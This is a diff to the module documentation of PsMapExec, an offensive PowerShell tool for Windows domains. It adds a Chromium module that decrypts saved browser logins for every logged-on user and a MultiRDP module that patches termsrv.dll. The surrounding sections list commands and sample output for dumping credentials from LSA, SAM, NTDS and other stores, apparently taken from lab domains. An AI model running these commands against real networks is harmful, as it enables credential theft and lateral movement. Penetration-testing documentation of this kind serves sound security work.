@@ -16,6 +16,7 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
 <h2>⚔️ All Modules (Excluding LDAP)</h2>
 <ul>
   <li><a href="#amnesiac">Amnesiac</a></li>
+  <li><a href="#chromium">Chromium</a></li>
   <li><a href="#console-history">Console History</a></li>
   <li><a href="#dpapi">DPAPI</a></li>
   <li><a href="#eventcreds">EventCreds</a></li>
@@ -27,6 +28,7 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
   <li><a href="#logonpasswords">LogonPasswords</a></li>
   <li><a href="#lsa">LSA</a></li>
   <li><a href="#mdf">MDF</a></li>
+  <li><a href="#multirdp">MultiRDP</a></li>
   <li><a href="#notepad">Notepad</a></li>
   <li><a href="#ntds">NTDS</a></li>
   <li><a href="#ntlm">NTLM</a></li>
@@ -106,6 +108,7 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
 
 <h2>🔑 Dump Creds</h2>
 <ul>
+  <li><a href="#chromium">Chromium</a></li>
   <li><a href="#dpapi">DPAPI</a></li>
   <li><a href="#ekeys">ekeys</a></li>
   <li><a href="#firefox">Firefox</a></li>
@@ -184,6 +187,91 @@ PsMapExec [Method] -Targets [Targets] -Module Amnesiac
 
 &nbsp;
 
+<a name="chromium"></a>
+## > Chromium
+
+### Description
+
+By default, connects to the remote computer and impersonates each user with a logon session to decrypt both v10 and v20 chromium based encrypted blobs to extract browser logins in cleartext.
+
+Supported Browsers
+- Microsoft Edge
+- Google Chrome
+- Chromium
+
+This module can also be executed with `-Option chromium:self` to decrypt in the context of the authenticating user instead of all users.
+
+For each system, output is stored in `$pwd\PME\PME\Chromium\`
+
+### Optional Parameters
+
+| Parameter    | Value | Description                              |
+|--------------|-------|------------------------------------------|
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results          |
+| -Option | `chromium:self`   | Decrypts only in the context of the authenticating user         |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -Targets [Targets] -Module Chromium -ShowOutput
+```
+
+&nbsp;
+
+> Example Output
+```
+PS > PsMapExec wmi -Targets all -Module Chromium -ShowOutput
+
+WMI   KINGSLANDING   SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+
+=========== Invoking Command as bob ===========
+
+[*] Google Chrome
+[+] Decrypted Credentials
+
+Target                 Username               Password
+------                 --------               --------
+https://tryhackme.com/ bob@chrome_browser.com Password4bob
+
+=========== Invoking Command as moe ===========
+
+[*] Microsoft Edge
+[+] Decrypted Credentials
+
+Target                 Username              Password
+------                 --------              --------
+https://tryhackme.com/ user@edge_browser.com asdadsad
+
+[*] Google Chrome
+[+] Decrypted Credentials
+
+Target                 Username                Password
+------                 --------                --------
+https://tryhackme.com/ user@chrome-Browser.com Password123!!
+```
+
+&nbsp;
+
+> Example Output (-Option `chromium:self`)
+```
+PS > PsMapExec wmi -Targets all -Username Moe -Password Password123 -Module Chromium -ShowOutput -Option chromium:self
+
+WMI    KINGSLANDING   SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+
+[*] Google Chrome
+[+] Decrypted Credentials
+
+Target                 Username                Password
+------                 --------                --------
+https://tryhackme.com/ user@chrome-Browser.com Password123!!
+```
+
+&nbsp;
+
+&nbsp;
+
 <a name="console-history"></a>
 ## > Console History
 
@@ -206,6 +294,9 @@ For each system output is stored in `$pwd\PME\PME\Console History\`
 # Standard execution
 PsMapExec [Method] -Targets [Targets] -Module ConsoleHistory -ShowOutput
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec wmi -Targets all -Module ConsoleHistory -ShowOutput
@@ -252,6 +343,8 @@ For each system output is stored in `$pwd\PME\PME\DPAPI\`
 ```powershell
 PsMapExec WMI -Targets [Targets] -Module DPAPI -ShowOutput
 ```
+
+&nbsp;
 
 > Example Output
 ```
@@ -322,6 +415,9 @@ For each system output is stored in `$pwd\PME\EventCreds\`
 # Standard execution
 PsMapExec [Method] -Targets [Targets] -Module EventCreds -ShowOutput
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec wmi -Targets all -Module ekeys -ShowOutput
@@ -380,6 +476,9 @@ For each system output is stored in `$pwd\PME\eKeys\`
 # Standard execution
 PsMapExec [Method] -Targets [Targets] -Module eKeys -ShowOutput
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec wmi -Targets all -Module ekeys -ShowOutput
@@ -431,6 +530,9 @@ The table below shows the possible values for the notes field.
 | rc4_hmac_nt=Empty Password                 | The rc4 value is equal to that of an empty password. |
 | Cleartext Password                         | Cleartext password was parsed from the results. This is only highlighted on user accounts and omitted for computer accounts. |
 | Domain Admin<br>Enterprise Admin<br>Server Operator<br>Account Operator | The account is a member of a high value group. |
+
+&nbsp;
+
 
 > Example Output (Parsing)
 ```
@@ -493,6 +595,8 @@ For each system output is stored in `$pwd\PME\PME\User Files\`
 PsMapExec [Method] -Targets [Targets] -Module Files -ShowOutput
 ```
 
+&nbsp;
+
 >  Example Output
 ```
 PS C:\Users\moe> PsMapExec wmi -Targets all -username moe -Password Password123! -module files -ShowOutput
@@ -552,6 +656,8 @@ For each system output is stored in `$pwd\PME\PME\FileZilla\`
 PsMapExec [Method] -Targets [Targets] -Module FileZilla -ShowOutput
 ```
 
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec winrm -Targets all -Module filezilla -ShowOutput
@@ -603,6 +709,9 @@ For each system output is stored in `$pwd\PME\Tickets\Firefox\`
 # Standard execution
 PsMapExec [Method] -Targets [Targets] -Module Firefox -ShowOutput
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec WMI -Targets Workstations -Domain essos.local -Module firefox -ShowOutput
@@ -646,6 +755,8 @@ PsMapExec [Method] -Targets [Targets] -Module KerbDump -ShowOutput
 # Monitor collection for 15 minutes on remote host
 PsMapExec [Method] -Targets [Targets] -Module KerbDump -ShowOutput -Option "kerbdump:monitor:15"
 ```
+
+&nbsp;
 
 > Example Output
 ```
@@ -710,6 +821,8 @@ The table below shows the possible values for the notes field.
 | TGT                                        | Represents a TGT ticket |
 | AdminCount=1                               | Identifies an account that may hold privileged permissions within the domain |
 | Domain Admin<br>Enterprise Admin<br>Server Operator<br>Account Operator | The account is a member of one of these privileged groups |
+
+&nbsp;
 
 > Example Output (Parsing)
 ```
@@ -776,6 +889,8 @@ Output for each system is stored in `$pwd\PME\LogonPasswords\`
 PsMapExec [Method] -Targets [Targets] -Module LogonPasswords -ShowOutput
 ```
 
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec winrm -Targets servers -Module logonpasswords -ShowOutput
@@ -829,6 +944,8 @@ The table below shows the possible values for the notes field.
 | Domain Admin<br>Enterprise Admin<br>Server Operator<br>Account Operator | The account is a member of a high value group. |
 
 At the end of parsing all unique NTLM hashes will be shown in the console window. A Hashcat ready file will also be populated for collected NTLM hashes in `$pwd\PME\LogonPasswords\.AllUniqueNTLM.txt`
+
+&nbsp;
 
 > Example Output (Parsing)
 ```
@@ -898,6 +1015,8 @@ Output for each system is stored in `$pwd\PME\LSA\`
 # Standard execution
 PsMapExec [Method] -Targets [Targets] -Module LSA -ShowOutput
 ```
+
+&nbsp;
 
 > Example Output
 ```
@@ -969,6 +1088,9 @@ Which is based on the original work of [XPN](https://github.com/xpn/Powershell-P
 # Standard execution
 PsMapExec [Method] -Targets [Targets] -Module MDF -ShowOutput
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PsMapExec WinRM -Targets servers -Module mdf -ShowOutput
@@ -984,6 +1106,54 @@ WinRM   172.16.109.188  sql11.final.com    Windows Server 2019 Standard   [+] SU
 
 Name  : sa
 Value : 0x02003D821CF3B3D1DE294A3CFED043AD755B33D3258A39A706B3AA282F72A81D50
+```
+
+&nbsp;
+
+&nbsp;
+
+<a name="multiRDP"></a>
+## > MultiRDP
+
+### Description
+
+Patches termsrv.dll on the remote host to allow for Muliple RDP connections. 
+
+### Optional Parameters
+
+| Parameter    | Value   | Description |
+|-------------|---------|-------------|
+| -SuccessOnly | N/A    | Display only successful results |
+| -Option | `MultiRDP:Enable`   | Enables MultiRDP |
+| -Option | `MultiRDP:Disable`   | Disables MultiRDP |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -Targets [Targets] -Module MultiRDP -Option MultiRDP:Enable -ShowOutput
+```
+
+&nbsp;
+
+> Example Output
+```
+PS > PsMapExec SMB -Targets Workstations -Module MultiRDP -Option MultiRDP:Enable -ShowOutput
+
+SMB  192.168.56.199  GOAD-WS08   ESSOS.LOCAL   Windows 10 Pro   [+] SUCCESS
+
+[*] Starting MultiRDP enable process...
+[*] The Remote Desktop Services (TermService) has been stopped successfully.
+[*] Owner of termsrv.dll: NT AUTHORITY\SYSTEM
+
+SUCCESS: The file (or folder): "C:\Windows\System32\termsrv.dll" now owned by user "ESSOS\GOAD-WS08$".
+processed file: C:\Windows\System32\termsrv.dll
+Successfully processed 1 files; Failed processing 0 files
+
+[*] Detected OS: Windows 10
+[*] The file is already patched. No changes are needed.
+
+[*] MultiRDP has been enabled
 ```
 
 &nbsp;
@@ -1021,9 +1191,11 @@ For each system output is stored in `$pwd\PME\PME\Notepad\`
 PsMapExec [Method] -Targets [Targets] -Module Notepad -ShowOutput
 ```
 
-### > Example Output
-```
+&nbsp;
 
+> Example Output
+
+```
 PS > PsMapExec wmi -Targets all -Module notepad -ShowOutput
 
 WMI   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [*] NO RESULTS
@@ -1081,6 +1253,9 @@ Output for each system is stored in `$pwd\PME\DCSync\DCSync_Full_Dump`
 # Standard execution
 PsMapExec [Method] -Targets [Targets] -Module NTDS -ShowOutput
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec wmi -Targets DC02 -Module NTDS -ShowOutput
@@ -1166,6 +1341,9 @@ PsMapExec [Method] -Targets [Targets] -Module RDP -Option "RDP:Enable"
 # Disable RDP on remote systems
 PsMapExec [Method] -Targets [Targets] -Module RDP -Option "RDP:Disable"
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec wmi -Targets all -module rdp -Option rdp:disable
@@ -1221,6 +1399,8 @@ Output for  NTLM is stored `$PWD\PME\NTLM\`
 ```powershell
 PsMapExec [Method] -Targets [Targets] -Module ntlm -ShowOutput
 ```
+
+&nbsp;
 
 > Example Output
 ```
@@ -1303,6 +1483,8 @@ For each system output is stored in $pwd\PME\PME\SAM\\
 PsMapExec [Method] -Targets [Targets] -Module SAM -ShowOutput
 ```
 
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec winrm -Targets all -Module sam -ShowOutput
@@ -1327,6 +1509,8 @@ MSSQL_Admin:1000:aad3b435b51404eeaad3b435b51404ee:9bff06fe611486579fb74037890fda
 PsMapExec parses the results from each system and presents them in a readable, digestible format. It identifies systems that are reusing SAM hashes and outputs all collected hashes in a hashcat-compatible format.
 
 Each hash is prefixed with the system name it was extracted from, making identification easier without compromising hashcat compatibility.
+
+&nbsp;
 
 > Example Output (Parsing)
 ```
@@ -1377,6 +1561,9 @@ Dumps local SCCM secrets for Network Access Account credentials and Task sequenc
 ```powershell
 PsMapExec [Method] -Targets [Targets] -Module sccm -ShowOutput
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec WinRM -Targets sccm-distro -Module sccm -ShowOutput
@@ -1487,6 +1674,9 @@ successCodeList="0 3010" retryCount="0" runFromNet="false">
 
 ### Parsing
 PsMapExec will attempt to automatically parse extracted data to give an overview of interesting snippets.
+
+&nbsp;
+
 > Example Output (Parsing)
 ```
 Parsing Results
@@ -1539,6 +1729,8 @@ Output for  SessionExec is stored `$PWD\PME\SCCM\`.
 ```powershell
 PsMapExec [Method] -Targets [Targets] -Module SessionExec -ShowOutput
 ```
+
+&nbsp;
 
 > Example Output
 ```
@@ -1604,6 +1796,8 @@ Invoke-Inveigh -ConsoleOutput Y -NBNS Y -mDNS Y -HTTPS Y -Proxy Y -IP 10.10.10.1
 PsMapExec [Method] -Targets [Targets] -Module SessionRelay -ListenerIP 10.10.10.11
 ```
 
+&nbsp;
+
 > Example Output (PsMapExec)
 ```
 PS > PsMapExec wmi -Targets MSSQL02 -Module SessionRelay -ShowOutput  -ListenerIP 10.10.10.11
@@ -1615,6 +1809,8 @@ WMI   10.10.10.6      MSSQL02.security.local   Windows Server 2019 Standard   [+
 [+] Relaying as moe under Session ID:2
 [+] Relaying as administrator under Session ID:3
 ```
+
+&nbsp;
 
 > Example Output (Inveigh Capture)
 ```
@@ -1682,6 +1878,8 @@ Connects to the remote system and looks for SSH keys and known hosts within each
 ```powershell
 PsMapExec [Method] -Targets [Targets] -Module SSH -ShowOutput
 ```
+
+&nbsp;
 
 > Example Output
 ```
@@ -1751,6 +1949,8 @@ Output for  TGTDeleg is stored `$PWD\PME\TGTDeleg\`.
 # Standard execution
 PsMapExec [Method] -Targets [Targets] -Module TGTDeleg
 ```
+
+&nbsp;
 
 > Example Output
 ```
@@ -1826,6 +2026,8 @@ For each system output is stored in `$pwd\PME\PME\VNC\`
 PsMapExec [Method] -Targets [Targets] -Module VNC -ShowOutput
 ```
 
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec winrm -Targets servers -Module vnc -ShowOutput
@@ -1879,6 +2081,8 @@ For each system output is stored in `$pwd\PME\PME\Wi-Fi\`
 PsMapExec [Method] -Targets [Targets] -Module WiFi -ShowOutput
 ```
 
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec smb-Targets servers -Module wifi -ShowOutput
@@ -1918,6 +2122,8 @@ For each system output is stored in `$pwd\PME\PME\WinSCP\`
 # Standard execution
 PsMapExec [Method] -Targets [Targets] -Module WinSCP -ShowOutput
 ```
+
+&nbsp;
 
 > Example Output
 ```
@@ -2116,6 +2322,9 @@ Enumerate user and computer objects configured for constrained delegation
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module ConstrainedDelegation
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec LDAP -Targets winterfell -domain north.sevenkingdoms.local -module ConstrainedDelegation
@@ -2158,6 +2367,9 @@ Enumerate user and computer objects configured for unconstrained delegation
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -module unconstrainedDelegation
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -module unconstrainedDelegation
@@ -2185,6 +2397,9 @@ Obtains each user and group with AdminCount=1 set.
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module AdminCount
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS C:\Users\moe\Desktop> PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -Module AdminCount
@@ -2219,6 +2434,9 @@ Obtains each computer object dinstinguishedName in the domain.
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module ComputerDNs
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec LDAP -Targets meereen -domain essos.local -Module ComputerSIDs
@@ -2241,6 +2459,9 @@ Obtains each computer object SID in the domain
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module ComputerSIDs
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS C:\Users\moe\Desktop> PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -Module ComputerSIDs
@@ -2280,6 +2501,9 @@ Obtains each user object that has a description.
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module UserDescriptions
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -u rc4 -p Password123 -Module UserDescriptions
@@ -2308,6 +2532,9 @@ Obtains each user that has logon restrictions applied
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module UserLogonRestrictions
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -Module UserLogonRestrictions
@@ -2328,6 +2555,9 @@ Obtains each user that has the ```userPassword``` or ```unixUserPassword``` attr
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module UserPasswords
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -u rc4 -p Password123 -Module UserPasswords
@@ -2347,6 +2577,9 @@ Obtains each user object dinstinguishedName in the domain.
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module UserDNs
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec LDAP -Targets meereen -domain essos.local -Module UserDNs
@@ -2374,6 +2607,9 @@ Obtains each user SID in the domain
 ```powershell
 PsMapExec LDAP -Targets [Targets] -Domain [Domain] -Module UserSIDs
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS C:\Users\moe\Desktop> PsMapExec LDAP -Targets kingslanding -domain sevenkingdoms.local -Module UserSIDs
@@ -2447,6 +2683,9 @@ Performs authenticated timeroasting. Output for this module will be written to `
 ```powershell
 PsMapExec LDAP -Targets [Target] -Domain [Domain] -Module timeroast -ShowOutput
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec ldap -Targets DC01 -Module timeroast -ShowOutput
@@ -2469,6 +2708,9 @@ Validates the authenticating user to the LDAP server.
 ```powershell
 PsMapExec LDAP -Targets [Target] -Domain [Domain] -Module whoami
 ```
+
+&nbsp;
+
 > Example Output
 ```
 PS > PsMapExec LDAP -Targets all -Domain essos.local -Username khal.drogo -Password horse -Module whoami
